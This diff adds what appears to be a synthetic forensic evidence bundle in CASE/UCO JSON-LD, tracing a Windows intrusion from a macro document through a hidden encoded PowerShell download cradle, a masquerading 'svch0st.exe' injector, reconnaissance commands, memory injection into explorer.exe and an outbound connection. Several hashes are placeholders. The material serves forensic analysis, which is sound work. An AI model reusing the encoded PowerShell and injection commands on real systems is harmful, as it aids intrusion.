@@ -1,0 +1,391 @@
+{
+  "@context": {
+    "uco-core": "https://unifiedcyberontology.org/ontology/uco/core#",
+    "uco-identity": "https://unifiedcyberontology.org/ontology/uco/identity#",
+    "uco-observable": "https://unifiedcyberontology.org/ontology/uco/observable#",
+    "uco-action": "https://unifiedcyberontology.org/ontology/uco/action#",
+    "case-investigation": "https://ontology.caseontology.org/case/investigation#",
+    "xsd": "http://www.w3.org/2001/XMLSchema#"
+  },
+  "@graph": [
+    {
+      "@id": "urn:uuid:495c247b-3247-43a7-bd8d-d6db8f3aa330",
+      "@type": "uco-identity:Identity",
+      "name": "Principal DFIR Researcher",
+      "role": "Principal DFIR Forensic Analyst"
+    },
+    {
+      "@id": "urn:uuid:2a4516a5-948e-41eb-ae6d-0916f061ec8b",
+      "@type": "case-investigation:InvestigativeCase",
+      "name": "DFIR AI Forensic Analysis: CASE-2026-CLI-001",
+      "caseId": "CASE-2026-CLI-001",
+      "initiatedTime": "2026-11-06T14:48:56.680241+00:00",
+      "investigator": "urn:uuid:495c247b-3247-43a7-bd8d-d6db8f3aa330"
+    },
+    {
+      "@id": "urn:uuid:a05f6bc7-5707-456b-9b01-1062fbe4a13c",
+      "@type": "uco-observable:File",
+      "filePath": "C:\\Windows\\System32\\services.exe",
+      "fileName": "services.exe",
+      "hashes": {
+        "sha256": "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
+        "md5": "8b1a9953c4611296a827abf8c47804d7"
+      }
+    },
+    {
+      "@id": "urn:uuid:f298371f-b71c-4107-a0aa-a713e2fb112c",
+      "@type": "uco-observable:Process",
+      "pid": 640,
+      "ppid": 520,
+      "name": "services.exe",
+      "commandLine": "C:\\Windows\\system32\\services.exe",
+      "startTime": "2026-11-06T10:14:02.120Z",
+      "creatorUser": "NT AUTHORITY\\SYSTEM",
+      "image": "urn:uuid:a05f6bc7-5707-456b-9b01-1062fbe4a13c",
+      "forensicProvenance": {
+        "sourceChannel": "Microsoft-Windows-Sysmon/Operational",
+        "eventRecordId": 1001,
+        "eventId": 1
+      },
+      "currentDirectory": "C:\\Windows\\system32\\"
+    },
+    {
+      "@id": "urn:uuid:fce72454-f39d-4cad-bdac-b40f6a087bca",
+      "@type": "uco-action:Action",
+      "actionName": "ProcessSpawn",
+      "startTime": "2026-11-06T10:14:02.120Z",
+      "targetProcess": "urn:uuid:f298371f-b71c-4107-a0aa-a713e2fb112c",
+      "parentPid": 520,
+      "eventRecordId": 1001
+    },
+    {
+      "@id": "urn:uuid:6bfe319d-d56a-4f18-8bc1-3f9799b462f5",
+      "@type": "uco-observable:File",
+      "filePath": "C:\\Windows\\System32\\svchost.exe",
+      "fileName": "svchost.exe",
+      "hashes": {
+        "sha256": "4a6829707297e68cf0cfd1ebcc927705193ec176bc5a646c2436d4df6a9b407a",
+        "md5": "0c12ef9021481bca6a1955b28d5bb26e"
+      }
+    },
+    {
+      "@id": "urn:uuid:37397554-eef7-4148-b8ee-267745e0bc88",
+      "@type": "uco-observable:Process",
+      "pid": 880,
+      "ppid": 640,
+      "name": "svchost.exe",
+      "commandLine": "C:\\Windows\\system32\\svchost.exe -k DcomLaunch -p",
+      "startTime": "2026-11-06T10:14:15.340Z",
+      "creatorUser": "NT AUTHORITY\\SYSTEM",
+      "image": "urn:uuid:6bfe319d-d56a-4f18-8bc1-3f9799b462f5",
+      "forensicProvenance": {
+        "sourceChannel": "Microsoft-Windows-Sysmon/Operational",
+        "eventRecordId": 1002,
+        "eventId": 1
+      },
+      "currentDirectory": "C:\\Windows\\system32\\"
+    },
+    {
+      "@id": "urn:uuid:a45b34eb-e1f3-4f32-a7a1-1b2b0706ab41",
+      "@type": "uco-action:Action",
+      "actionName": "ProcessSpawn",
+      "startTime": "2026-11-06T10:14:15.340Z",
+      "targetProcess": "urn:uuid:37397554-eef7-4148-b8ee-267745e0bc88",
+      "parentPid": 640,
+      "eventRecordId": 1002
+    },
+    {
+      "@id": "urn:uuid:3fdc5e00-8593-44a3-9e07-f94db96b8327",
+      "@type": "uco-observable:File",
+      "filePath": "C:\\Windows\\explorer.exe",
+      "fileName": "explorer.exe",
+      "hashes": {
+        "sha256": "112233445566778899aabbccddeeff00112233445566778899aabbccddeeff00",
+        "md5": "d41d8cd98f00b204e9800998ecf8427e"
+      }
+    },
+    {
+      "@id": "urn:uuid:62679247-c9cc-4637-8a61-9b7fd1cdd827",
+      "@type": "uco-observable:Process",
+      "pid": 1840,
+      "ppid": 1024,
+      "name": "explorer.exe",
+      "commandLine": "C:\\Windows\\Explorer.EXE",
+      "startTime": "2026-11-06T10:15:00.000Z",
+      "creatorUser": "CORP\\jdoe",
+      "image": "urn:uuid:3fdc5e00-8593-44a3-9e07-f94db96b8327",
+      "forensicProvenance": {
+        "sourceChannel": "Microsoft-Windows-Sysmon/Operational",
+        "eventRecordId": 1003,
+        "eventId": 1
+      },
+      "currentDirectory": "C:\\Windows\\"
+    },
+    {
+      "@id": "urn:uuid:b9cb2527-5033-44b6-9b92-13d357f8049c",
+      "@type": "uco-action:Action",
+      "actionName": "ProcessSpawn",
+      "startTime": "2026-11-06T10:15:00.000Z",
+      "targetProcess": "urn:uuid:62679247-c9cc-4637-8a61-9b7fd1cdd827",
+      "parentPid": 1024,
+      "eventRecordId": 1003
+    },
+    {
+      "@id": "urn:uuid:9d3964ff-9f1b-482b-a945-6aca3167bef2",
+      "@type": "uco-observable:File",
+      "filePath": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "fileName": "WINWORD.EXE",
+      "hashes": {
+        "sha256": "a1b2c3d4e5f60718293a4b5c6d7e8f90a1b2c3d4e5f60718293a4b5c6d7e8f90",
+        "md5": "f1f2f3f4f5f6f7f8f9f0f1f2f3f4f5f6"
+      }
+    },
+    {
+      "@id": "urn:uuid:1394d3ae-6b41-4d0f-80b1-88ab801338d0",
+      "@type": "uco-observable:Process",
+      "pid": 3020,
+      "ppid": 1840,
+      "name": "WINWORD.EXE",
+      "commandLine": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" /n \"C:\\Users\\jdoe\\Downloads\\Invoice_Q3.docm\"",
+      "startTime": "2026-11-06T10:30:12.450Z",
+      "creatorUser": "CORP\\jdoe",
+      "image": "urn:uuid:9d3964ff-9f1b-482b-a945-6aca3167bef2",
+      "forensicProvenance": {
+        "sourceChannel": "Microsoft-Windows-Sysmon/Operational",
+        "eventRecordId": 1040,
+        "eventId": 1
+      },
+      "currentDirectory": "C:\\Users\\jdoe\\Downloads\\"
+    },
+    {
+      "@id": "urn:uuid:1e97f04e-77f7-4db2-b4ed-2046822c0f6b",
+      "@type": "uco-action:Action",
+      "actionName": "ProcessSpawn",
+      "startTime": "2026-11-06T10:30:12.450Z",
+      "targetProcess": "urn:uuid:1394d3ae-6b41-4d0f-80b1-88ab801338d0",
+      "parentPid": 1840,
+      "eventRecordId": 1040
+    },
+    {
+      "@id": "urn:uuid:b1c8bbca-e406-490f-8267-241a60b8ad67",
+      "@type": "uco-observable:File",
+      "filePath": "C:\\Windows\\System32\\cmd.exe",
+      "fileName": "cmd.exe",
+      "hashes": {
+        "sha256": "9b71d224bd62f3785d96d46ad3ea3d733158a3b9952901552720e165369916e6",
+        "md5": "ad7e9f8d3d74d57a0473b89e13e61829"
+      }
+    },
+    {
+      "@id": "urn:uuid:cd09d555-cdef-40ff-b825-c94c3eda423e",
+      "@type": "uco-observable:Process",
+      "pid": 4112,
+      "ppid": 3020,
+      "name": "cmd.exe",
+      "commandLine": "C:\\Windows\\system32\\cmd.exe /c powershell.exe -nop -w hidden -enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ADsA",
+      "startTime": "2026-11-06T10:30:14.880Z",
+      "creatorUser": "CORP\\jdoe",
+      "image": "urn:uuid:b1c8bbca-e406-490f-8267-241a60b8ad67",
+      "forensicProvenance": {
+        "sourceChannel": "Microsoft-Windows-Sysmon/Operational",
+        "eventRecordId": 1041,
+        "eventId": 1
+      },
+      "currentDirectory": "C:\\Users\\jdoe\\AppData\\Local\\Temp\\"
+    },
+    {
+      "@id": "urn:uuid:f22c031e-e5c1-4f11-ada8-25b35d727e89",
+      "@type": "uco-action:Action",
+      "actionName": "ProcessSpawn",
+      "startTime": "2026-11-06T10:30:14.880Z",
+      "targetProcess": "urn:uuid:cd09d555-cdef-40ff-b825-c94c3eda423e",
+      "parentPid": 3020,
+      "eventRecordId": 1041
+    },
+    {
+      "@id": "urn:uuid:b1427cb8-166e-4c32-9e35-fe9fb3073a3c",
+      "@type": "uco-observable:File",
+      "filePath": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "fileName": "powershell.exe",
+      "hashes": {
+        "sha256": "3d4e5f6a7b8c9d0e1f2a3b4c5d6e7f8a9b0c1d2e3f4a5b6c7d8e9f0a1b2c3d4e",
+        "md5": "633a921d7b003a274b77f9508d51a6d9"
+      }
+    },
+    {
+      "@id": "urn:uuid:6900a161-c43a-4920-94bf-d8ce3e112682",
+      "@type": "uco-observable:Process",
+      "pid": 5280,
+      "ppid": 4112,
+      "name": "powershell.exe",
+      "commandLine": "powershell.exe -nop -w hidden -enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ADsA",
+      "startTime": "2026-11-06T10:30:15.110Z",
+      "creatorUser": "CORP\\jdoe",
+      "image": "urn:uuid:b1427cb8-166e-4c32-9e35-fe9fb3073a3c",
+      "forensicProvenance": {
+        "sourceChannel": "Microsoft-Windows-Sysmon/Operational",
+        "eventRecordId": 1042,
+        "eventId": 1
+      },
+      "currentDirectory": "C:\\Users\\jdoe\\AppData\\Local\\Temp\\"
+    },
+    {
+      "@id": "urn:uuid:d077c905-2257-4344-b7e4-0d2e281c503c",
+      "@type": "uco-action:Action",
+      "actionName": "ProcessSpawn",
+      "startTime": "2026-11-06T10:30:15.110Z",
+      "targetProcess": "urn:uuid:6900a161-c43a-4920-94bf-d8ce3e112682",
+      "parentPid": 4112,
+      "eventRecordId": 1042
+    },
+    {
+      "@id": "urn:uuid:58fbb941-3323-4b71-bb9e-5fe00a50350d",
+      "@type": "uco-observable:File",
+      "filePath": "C:\\Windows\\Temp\\svch0st.exe",
+      "fileName": "svch0st.exe",
+      "hashes": {
+        "sha256": "deadbeefcafebabe1122334455667788deadbeefcafebabe1122334455667788",
+        "md5": "beefcafe1234567890abcdef12345678"
+      }
+    },
+    {
+      "@id": "urn:uuid:cdd9a77c-7d3d-4381-b9e1-c4d851d1206d",
+      "@type": "uco-observable:Process",
+      "pid": 6200,
+      "ppid": 5280,
+      "name": "svch0st.exe",
+      "commandLine": "C:\\Windows\\Temp\\svch0st.exe -inject 1840",
+      "startTime": "2026-11-06T10:30:18.720Z",
+      "creatorUser": "NT AUTHORITY\\SYSTEM",
+      "image": "urn:uuid:58fbb941-3323-4b71-bb9e-5fe00a50350d",
+      "forensicProvenance": {
+        "sourceChannel": "Microsoft-Windows-Sysmon/Operational",
+        "eventRecordId": 1043,
+        "eventId": 1
+      },
+      "currentDirectory": "C:\\Windows\\Temp\\"
+    },
+    {
+      "@id": "urn:uuid:1ac21002-8685-46f1-99f1-4f4f02e37bf6",
+      "@type": "uco-action:Action",
+      "actionName": "ProcessSpawn",
+      "startTime": "2026-11-06T10:30:18.720Z",
+      "targetProcess": "urn:uuid:cdd9a77c-7d3d-4381-b9e1-c4d851d1206d",
+      "parentPid": 5280,
+      "eventRecordId": 1043
+    },
+    {
+      "@id": "urn:uuid:5e906736-7fea-439e-bc1f-4ac1ae7e3e4f",
+      "@type": "uco-observable:File",
+      "filePath": "C:\\Windows\\System32\\whoami.exe",
+      "fileName": "whoami.exe",
+      "hashes": {
+        "sha256": "887766554433221100ffeeddccbbaa99887766554433221100ffeeddccbbaa99",
+        "md5": "11223344556677889900aabbccddeeff"
+      }
+    },
+    {
+      "@id": "urn:uuid:dd611dd0-2d41-4716-8152-a5436e80c2d1",
+      "@type": "uco-observable:Process",
+      "pid": 6840,
+      "ppid": 6200,
+      "name": "whoami.exe",
+      "commandLine": "whoami /all",
+      "startTime": "2026-11-06T10:30:20.050Z",
+      "creatorUser": "NT AUTHORITY\\SYSTEM",
+      "image": "urn:uuid:5e906736-7fea-439e-bc1f-4ac1ae7e3e4f",
+      "forensicProvenance": {
+        "sourceChannel": "Microsoft-Windows-Sysmon/Operational",
+        "eventRecordId": 1044,
+        "eventId": 1
+      },
+      "currentDirectory": "C:\\Windows\\Temp\\"
+    },
+    {
+      "@id": "urn:uuid:7e063b5d-80b4-4b2d-9f93-7f37a9ce997d",
+      "@type": "uco-action:Action",
+      "actionName": "ProcessSpawn",
+      "startTime": "2026-11-06T10:30:20.050Z",
+      "targetProcess": "urn:uuid:dd611dd0-2d41-4716-8152-a5436e80c2d1",
+      "parentPid": 6200,
+      "eventRecordId": 1044
+    },
+    {
+      "@id": "urn:uuid:aa39ff33-aa54-41fc-9c46-cca0bd9dac69",
+      "@type": "uco-observable:File",
+      "filePath": "C:\\Windows\\System32\\net.exe",
+      "fileName": "net.exe",
+      "hashes": {
+        "sha256": "feedbeef12345678feedbeef12345678feedbeef12345678feedbeef12345678",
+        "md5": "cafecafe1234567812345678cafecafe"
+      }
+    },
+    {
+      "@id": "urn:uuid:9bc95e85-7cff-4fcb-b145-254271413eee",
+      "@type": "uco-observable:Process",
+      "pid": 7120,
+      "ppid": 6200,
+      "name": "net.exe",
+      "commandLine": "net user administrator",
+      "startTime": "2026-11-06T10:30:22.400Z",
+      "creatorUser": "NT AUTHORITY\\SYSTEM",
+      "image": "urn:uuid:aa39ff33-aa54-41fc-9c46-cca0bd9dac69",
+      "forensicProvenance": {
+        "sourceChannel": "Microsoft-Windows-Sysmon/Operational",
+        "eventRecordId": 1045,
+        "eventId": 1
+      },
+      "currentDirectory": "C:\\Windows\\Temp\\"
+    },
+    {
+      "@id": "urn:uuid:5c9777ad-0630-4162-8d4c-dd4c2b318d37",
+      "@type": "uco-action:Action",
+      "actionName": "ProcessSpawn",
+      "startTime": "2026-11-06T10:30:22.400Z",
+      "targetProcess": "urn:uuid:9bc95e85-7cff-4fcb-b145-254271413eee",
+      "parentPid": 6200,
+      "eventRecordId": 1045
+    },
+    {
+      "@id": "urn:uuid:2eac0ad2-6589-4f80-886d-77f8f56624ac",
+      "@type": "uco-observable:MemoryFacet",
+      "targetProcess": "urn:uuid:62679247-c9cc-4637-8a61-9b7fd1cdd827",
+      "targetPid": 1840,
+      "targetProcessName": "explorer.exe",
+      "baseAddress": "0x7ff7a1200000",
+      "vadTag": "VadS",
+      "memoryProtection": "PAGE_EXECUTE_READWRITE",
+      "commitCharge": 2,
+      "hexdumpSnippet": "4d 5a 90 00 03 00 00 00 04 00 00 00 ff ff 00 00 b8 00 00 00 00 00 00 00 40 00 00 00 00 00 00 00",
+      "disasmSnippet": "pop rax; mov rdi, [rsp+0x28]; call qword ptr [rax+0x10]; jmp qword ptr [rip+0x420]",
+      "isUnbackedRWX": true
+    },
+    {
+      "@id": "urn:uuid:ca5eb068-563c-4bd5-863f-414593357bc5",
+      "@type": "uco-action:Action",
+      "actionName": "MemoryInjection",
+      "targetProcess": "urn:uuid:62679247-c9cc-4637-8a61-9b7fd1cdd827",
+      "memoryFacet": "urn:uuid:2eac0ad2-6589-4f80-886d-77f8f56624ac",
+      "description": "Process hollowing/injection into explorer.exe at VAD 0x7ff7a1200000 (RWX)"
+    },
+    {
+      "@id": "urn:uuid:a1f21b77-b33f-4312-a85f-2ee78bc9d447",
+      "@type": "uco-observable:NetworkConnection",
+      "ownerProcess": "urn:uuid:62679247-c9cc-4637-8a61-9b7fd1cdd827",
+      "ownerPid": 1840,
+      "protocol": "TCP",
+      "srcIp": "192.168.1.45",
+      "srcPort": 49822,
+      "dstIp": "185.220.101.5",
+      "dstPort": 443,
+      "state": "ESTABLISHED",
+      "memoryOffset": "0xffff9801a5201080",
+      "createdTime": "2026-11-06T10:30:25Z"
+    }
+  ],
+  "bundleMetadata": {
+    "specificationVersion": "CASE 2.0 / UCO 2.0",
+    "generatedAt": "2026-11-06T14:48:56.680345+00:00",
+    "totalEntities": 32
+  }
+}
